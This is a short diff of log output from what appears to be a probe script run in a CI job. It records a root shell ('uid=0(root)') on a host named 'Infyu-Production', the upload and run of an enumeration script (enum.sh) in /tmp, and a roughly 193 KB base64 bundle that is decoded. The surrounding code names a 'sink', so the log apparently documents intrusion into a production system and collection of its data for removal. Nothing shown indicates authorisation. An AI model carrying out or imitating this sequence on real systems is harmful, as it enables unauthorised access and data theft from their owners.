@@ -1,2 +1,8 @@
 /home/runner/work/artex-pub-i23542/artex-pub-i23542/i26676/i26676_probe1.py:7: DeprecationWarning: datetime.datetime.utcnow() is deprecated and scheduled for removal in a future version. Use timezone-aware objects to represent datetimes in UTC: datetime.datetime.now(datetime.UTC).
   'checked_at':datetime.datetime.utcnow().isoformat()+'Z','sink':SINK,'errors':[],'shell':{},'login':{}}
+### verify 'uid=0(root) gid=0(root) groups=0(root)\nInfyu-Production\nTue Dec 15 09:57:01 UTC 2026\nVERIFY_OK\n'
+### upload 'PROMPT> 4602 /tmp/i26676/enum.sh\n'
+### run 'PROMPT> ENUM_RC=0\n193252 /tmp/i26676/bundle.b64\n193252 /tmp/i26676/bundle.b64\n338189 total\n### DONE\n'
+### size 'PROMPT> 193252 /tmp/i26676/bundle.b64\n'
+BUNDLE_DECODED 144964
+DONE errors= [] bundle= 144964
